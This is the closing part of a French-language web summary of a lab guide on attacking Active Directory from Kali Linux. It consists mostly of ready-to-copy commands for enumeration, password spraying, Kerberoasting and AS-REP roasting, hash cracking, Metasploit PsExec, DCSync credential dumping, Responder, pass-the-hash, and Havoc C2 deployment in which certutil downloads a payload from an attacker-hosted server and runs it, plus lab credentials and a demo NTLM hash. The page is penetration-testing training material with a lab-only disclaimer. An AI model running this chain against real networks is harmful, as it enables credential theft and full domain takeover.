+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>ifconfig
+route<span> </span>-n
+nbtscan<span> </span>-r<span> </span><span>"</span><span>$subnet</span><span>"</span>
+</code></pre></section><h3 id="nmap">Nmap</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1564) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>nmap<span> </span>-p-<span> </span>--min-rate<span>=</span><span>10000</span><span> </span>-Pn<span> </span><span>$ip</span><span> </span>-n
+</code></pre></section><span id="cmd-1629"></span><div>CMD-1629 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>nmap<span> </span>-sV<span> </span><span>$ip</span><span> </span>-n<span> </span><span>\</span>
+-p389,636<span> </span><span>\</span>
+--script<span> </span>ldap-search.nse<span> </span><span>\</span>
+-Pn
+</code></pre></section><h3 id="users">Users</h3>
+<span id="cmd-1630"></span><div>CMD-1630 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span><span>\</span>
+--dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span><span>\</span>
+-U<span> </span>--full
+</code></pre></section><h3 id="groups">Groups</h3>
+<span id="cmd-1631"></span><div>CMD-1631 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span><span>\</span>
+--dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span><span>\</span>
+-G
+</code></pre></section><h3 id="spn">SPN</h3>
+<span id="cmd-1632"></span><div>CMD-1632 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span><span>\</span>
+--dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span><span>\</span>
+--user-spns
+</code></pre></section><h3 id="kerberoast-candidates">Kerberoast candidates</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1572) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./GetUserSPNs.py<span> </span>-request<span> </span><span>"</span><span>$domain</span><span>"</span>
+</code></pre></section><h3 id="as-rep-candidates">AS-REP candidates</h3>
+<span id="cmd-1633"></span><div>CMD-1633 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./GetNPUsers.py<span> </span><span>\</span>
+-request<span> </span><span>"</span><span>$domain</span><span>/"</span><span> </span><span>\</span>
+-dc-ip<span> </span><span>$ip</span>
+</code></pre></section><h3 id="smb-anonymous">SMB anonymous</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1574) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>smbclient<span> </span>-L<span> </span><span>"//</span><span>$ip</span><span>"</span><span> </span>-N
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1575) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>smbclient<span> </span><span>"//</span><span>$ip</span><span>/Common"</span><span> </span>-N
+</code></pre></section><h3 id="password-spray-kerberos">Password spray Kerberos</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1578) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./kerbrute<span> </span>passwordspray<span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+<span>"</span><span>$usersfile</span><span>"</span><span> </span><span>\</span>
+<span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+--dc<span> </span><span>"</span><span>$ip</span><span>"</span>
+</code></pre></section><h3 id="password-spray-smb">Password spray SMB</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1579) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>crackmapexec<span> </span>smb<span> </span><span>$ip</span><span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$usersfile</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span>
+</code></pre></section><h3 id="password-spray-winrm">Password spray WinRM</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1581) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>crackmapexec<span> </span>winrm<span> </span><span>$ip</span><span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$usersfile</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span>
+</code></pre></section><h3 id="kerberoast">Kerberoast</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1582) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./GetUserSPNs.py<span> </span><span>\</span>
+-request<span> </span><span>\</span>
+<span>"</span><span>$domain</span><span>/</span><span>$user</span><span>:</span><span>$password</span><span>"</span>
+</code></pre></section><h3 id="hashcat-kerberoast">Hashcat Kerberoast</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1583) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>hashcat<span> </span>-a<span> </span><span>0</span><span> </span>-m<span> </span><span>13100</span><span> </span><span>\</span>
+<span>"</span><span>$tgsfile</span><span>"</span><span> </span><span>\</span>
+<span>"</span><span>$wordlist</span><span>"</span><span> </span><span>\</span>
+--force
+</code></pre></section><h3 id="as-rep">AS-REP</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1584) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./GetNPUsers.py<span> </span>-request<span> </span><span>"</span><span>$domain</span><span>/"</span>
+</code></pre></section><h3 id="john-as-rep">John AS-REP</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1585) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>john<span> </span><span>"</span><span>$asrepfile</span><span>"</span><span> </span><span>\</span>
+--wordlist<span>=</span><span>"</span><span>$wordlist</span><span>"</span>
+</code></pre></section><h3 id="evil-winrm-py">Evil-WinRM-Py</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1586) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>evil-winrm-py<span> </span><span>\</span>
+-i<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+--no-colors
+</code></pre></section><h3 id="metasploit-psexec">Metasploit PsExec</h3>
+<span id="cmd-1634"></span><div>CMD-1634 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>msfconsole
+use exploit/windows/smb/psexec
+set RHOST 192.168.192.142
+set SMBUser user1
+set SMBPass Password@123
+exploit
+</code></pre></section><h3 id="authenticated-computer-enum">Authenticated computer enum</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1590) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+-C
+</code></pre></section><h3 id="unconstrained-delegation">Unconstrained delegation</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1592) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+--unconstrained-computer
+</code></pre></section><h3 id="bloodhound">BloodHound</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1593) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>bloodhound-python<span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+-c<span> </span>All<span> </span><span>\</span>
+-dc<span> </span><span>"</span><span>$dchost</span><span>"</span><span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+-ns<span> </span><span>"</span><span>$ip</span><span>"</span>
+</code></pre></section><span id="cmd-1635"></span><div>CMD-1635 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>neo4j<span> </span>console
+bloodhound
+</code></pre></section><h3 id="domain-admin-check">Domain Admin check</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1597) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>./windapsearch.py<span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+-m<span> </span><span>'Domain Admins'</span>
+</code></pre></section><h3 id="dcsync-dump">DCSync / dump</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1598) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>impacket-secretsdump<span> </span><span>\</span>
+<span>"</span><span>$domain</span><span>/</span><span>$user</span><span>:</span><span>$password</span><span>@</span><span>$ip</span><span>"</span>
+</code></pre></section><h3 id="responder">Responder</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1601) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>responder<span> </span>-I<span> </span><span>"</span><span>$iface</span><span>"</span><span> </span>--wpad<span> </span>-v
+</code></pre></section><h3 id="john-ntlmv2">John NTLMv2</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1607) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>john<span> </span><span>"</span><span>$ntlmfile</span><span>"</span><span> </span><span>\</span>
+--wordlist<span>=</span>./PasswordList.txt
+</code></pre></section><h3 id="pass-the-hash">Pass-the-Hash</h3>
+<span id="cmd-1636"></span><div>CMD-1636 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./psexec.py<span> </span><span>\</span>
+<span>"</span><span>$domain</span><span>/administrator@</span><span>$pc1</span><span>"</span><span> </span><span>\</span>
+-hashes<span> </span><span>"</span><span>$hashes</span><span>"</span>
+</code></pre></section><h3 id="powershell-remoting">PowerShell Remoting</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1614) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>powershell</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code><span>Enter-PSSession</span> <span>-ComputerName</span> <span>PC1</span><span>.</span><span>thecyborg</span><span>.</span><span>lab</span>
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1615) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>powershell</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code><span>Enter-PSSession</span> <span>-ComputerName</span> <span>PC2</span><span>.</span><span>thecyborg</span><span>.</span><span>lab</span>
+</code></pre></section><h3 id="havoc">Havoc</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1618) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>nano<span> </span>/usr/share/havoc/profiles/havoc.yaotl
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1619) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>havoc<span> </span>server<span> </span>--profile<span> </span>/user/share/havoc/profiles/havoc.yaotl
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1620) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>havoc<span> </span>client
+</code></pre></section><h3 id="payload-delivery">Payload delivery</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1623) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python<span> </span>-m<span> </span>http.server<span> </span><span>9090</span>
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1624) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>cmd</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>certutil.exe -urlcache -f \
+http://192.168.192.128:9090/demon.x64.exe \
+demon.exe
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1625) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>cmd</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>demon.exe
+</code></pre></section><hr/>
+<h2 id="53-checklist-pratique">53. Checklist pratique</h2>
+<h3 id="reconnaissance">Reconnaissance</h3>
+<ul>
+<li>[ ] Identifier IP Kali.</li>
+<li>[ ] Identifier subnet.</li>
+<li>[ ] Découvrir les hosts avec <code>nbtscan</code>.</li>
+<li>[ ] Identifier le DC.</li>
+<li>[ ] Scanner tous les ports du DC.</li>
+<li>[ ] Identifier LDAP, Kerberos, SMB, WinRM, RDP.</li>
+</ul>
+<h3 id="unauthenticated-enumeration">Unauthenticated Enumeration</h3>
+<ul>
+<li>[ ] Domain users.</li>
+<li>[ ] Descriptions utilisateurs.</li>
+<li>[ ] Domain groups.</li>
+<li>[ ] SPN.</li>
+<li>[ ] AS-REP candidates.</li>
+<li>[ ] SMB anonymous shares.</li>
+<li>[ ] Fichiers sensibles.</li>
+</ul>
+<h3 id="exploitation">Exploitation</h3>
+<ul>
+<li>[ ] Générer <code>UserList.txt</code>.</li>
+<li>[ ] Password spray Kerberos.</li>
+<li>[ ] Password spray SMB.</li>
+<li>[ ] Password spray WinRM.</li>
+<li>[ ] Kerberoasting.</li>
+<li>[ ] AS-REP Roasting.</li>
+<li>[ ] Crack tickets/hashes.</li>
+<li>[ ] Tester Evil-WinRM-Py.</li>
+<li>[ ] Tester PsExec.</li>
+</ul>
+<h3 id="authenticated-enumeration">Authenticated Enumeration</h3>
+<ul>
+<li>[ ] Computers.</li>
+<li>[ ] Delegation.</li>
+<li>[ ] BloodHound collection.</li>
+<li>[ ] Neo4j.</li>
+<li>[ ] Analyser attack paths.</li>
+</ul>
+<h3 id="credential-harvest">Credential Harvest</h3>
+<ul>
+<li>[ ] Vérifier groupes privilégiés.</li>
+<li>[ ] DCSync si droits suffisants.</li>
+<li>[ ] Dump domain hashes.</li>
+<li>[ ] Responder si environnement vulnérable.</li>
+<li>[ ] Crack NTLMv2.</li>
+</ul>
+<h3 id="lateral-movement">Lateral Movement</h3>
+<ul>
+<li>[ ] Pass-the-Hash.</li>
+<li>[ ] PsExec.</li>
+<li>[ ] PowerShell Remoting.</li>
+<li>[ ] PC1.</li>
+<li>[ ] PC2.</li>
+<li>[ ] DC.</li>
+</ul>
+<h3 id="c2">C2</h3>
+<ul>
+<li>[ ] Configurer Havoc.</li>
+<li>[ ] Créer listener.</li>
+<li>[ ] Générer payload Demon.</li>
+<li>[ ] Héberger via HTTP.</li>
+<li>[ ] Télécharger avec <code>certutil</code>.</li>
+<li>[ ] Exécuter payload.</li>
+<li>[ ] Vérifier sessions multiples.</li>
+</ul>
+<hr/>
+<h2 id="54-points-techniques-importants-du-document">54. Points techniques importants du document</h2>
+<table>
+<thead>
+<tr>
+<th>Point</th>
+<th>Explication</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Enum anonyme LDAP</td>
+<td>Peut révéler beaucoup d’informations si mal configuré</td>
+</tr>
+<tr>
+<td><code>description</code></td>
+<td>Peut contenir par erreur des passwords</td>
+</tr>
+<tr>
+<td>SPN</td>
+<td>Permet d’identifier les comptes Kerberoastables</td>
+</tr>
+<tr>
+<td>Preauth disabled</td>
+<td>Rend possible AS-REP Roasting</td>
+</tr>
+<tr>
+<td>Open SMB share</td>
+<td>Peut contenir scripts / secrets</td>
+</tr>
+<tr>
+<td>Password spraying</td>
+<td>Teste un même password contre plusieurs users</td>
+</tr>
+<tr>
+<td>BloodHound</td>
+<td>Révèle les chemins de privilèges</td>
+</tr>
+<tr>
+<td>DCSync</td>
+<td>Permet de récupérer les secrets du domaine avec droits suffisants</td>
+</tr>
+<tr>
+<td>Responder</td>
+<td>Capture des authentifications NTLMv2 dans un réseau mal protégé</td>
+</tr>
+<tr>
+<td>PTH</td>
+<td>Utilise le hash NTLM sans mot de passe clair</td>
+</tr>
+<tr>
+<td>LAPS absent</td>
+<td>Réutilisation d’un admin local = mouvement latéral facilité</td>
+</tr>
+<tr>
+<td>WinRM</td>
+<td>Canal de shell distant</td>
+</tr>
+<tr>
+<td>PsExec</td>
+<td>Remote execution via SMB</td>
+</tr>
+<tr>
+<td>C2</td>
+<td>Centralise le contrôle des systèmes compromis</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="55-incoherences-coquilles-visibles-dans-le-pdf">55. Incohérences / coquilles visibles dans le PDF</h2><blockquote><p>Les commandes Kali sont normalisées avec $ip, $domain, $user, etc. Les valeurs exactes du laboratoire restent dans le Markdown et le document source.</p></blockquote>
+<p>Ces éléments sont conservés comme observations de la source :</p>
+<table>
+<thead>
+<tr>
+<th>Emplacement</th>
+<th>Valeur source</th>
+<th>Observation</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>windapsearch --user-spns</code></td>
+<td><code>192.198.192.142</code></td>
+<td>Le reste du lab utilise <code>192.168.192.142</code></td>
+</tr>
+<tr>
+<td>BloodHound <code>-d</code></td>
+<td><code>thecyborg.lb</code></td>
+<td>Le domaine est autrement présenté comme <code>thecyborg.lab</code></td>
+</tr>
+<tr>
+<td>DCSync script</td>
+<td><code>secretdump.py</code></td>
+<td>Le nom Impacket habituel est <code>secretsdump.py</code>, mais le PDF affiche <code>secretdump.py</code></td>
+</tr>
+<tr>
+<td>Havoc server path</td>
+<td><code>/user/share/...</code></td>
+<td>Le fichier montré est sous <code>/usr/share/...</code></td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h3 id="valeurs-originales-du-laboratoire">Valeurs originales et correspondances</h3><table><thead><tr><th>Variable</th><th>Valeur historique</th></tr></thead><tbody><tr><td><code>$ip</code></td><td><code>192.168.192.142 (DC)</code></td></tr><tr><td><code>$pc1</code></td><td><code>192.168.192.139</code></td></tr><tr><td><code>$lhost</code></td><td><code>192.168.192.128</code></td></tr><tr><td><code>$domain</code></td><td><code>thecyborg.lab</code></td></tr><tr><td><code>$user / $password</code></td><td><code>user1 / Password@123 (lab)</code></td></tr><tr><td><code>hash NTLM de démonstration</code></td><td><code>aad3b435b51404eeaad3b435b51404ee:a29f7623fd11550def0192de9246f46b</code></td></tr></tbody></table><h2 id="56-resume-final">56. Résumé final</h2>
+<p>Le document suit une chaîne offensive AD très claire :</p>
+<span id="cmd-1637"></span><div>CMD-1637 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>1. Découvrir le réseau
+2. Trouver le DC
+3. Scanner LDAP/Kerberos/SMB/WinRM
+4. Énumérer users/groups/SPN
+5. Chercher les shares anonymes
+6. Password spray
+7. Kerberoast
+8. AS-REP Roast
+9. Cracker les secrets
+10. Obtenir un shell
+11. Énumération authentifiée
+12. BloodHound
+13. DCSync
+14. Responder
+15. Pass-the-Hash
+16. PowerShell Remoting
+17. Déployer un C2
+</code></pre></section><p>Le message central du PDF est que <strong>l’énumération initiale et les mauvaises configurations Active Directory déterminent la majorité de la chaîne d’attaque</strong> : une fuite de compte, un password réutilisé, un SPN faible, une préauthentification Kerberos désactivée, un share SMB ouvert ou des droits de réplication excessifs peuvent progressivement mener à une compromission complète du domaine.</p>
+<hr/>
+<h3 id="source">Source</h3>
+<p>Résumé basé uniquement sur <code>Attacking Active Directory (AD) from Kali Linux(1).pdf</code>.</p>
+</article><div>Source citée dans le résumé : <em>Attacking Active Directory (AD) from Kali Linux(1).pdf</em>, Seang Y Phuon / THECyb0rg Lab. Le présent document restitue le résumé fourni, et non une vérification directe du PDF. Activités réservées à un laboratoire ou un périmètre explicitement autorisé.</div></div></div>
+<button id="topbtn">↑</button><div id="modal-bg"><div><div><span>⌕</span><input id="global-search"/><button id="closemodal">ESC</button></div><div id="matchinfo">Recherche dans les 56 sections</div><div id="matches"></div></div></div></body></main></body></html>
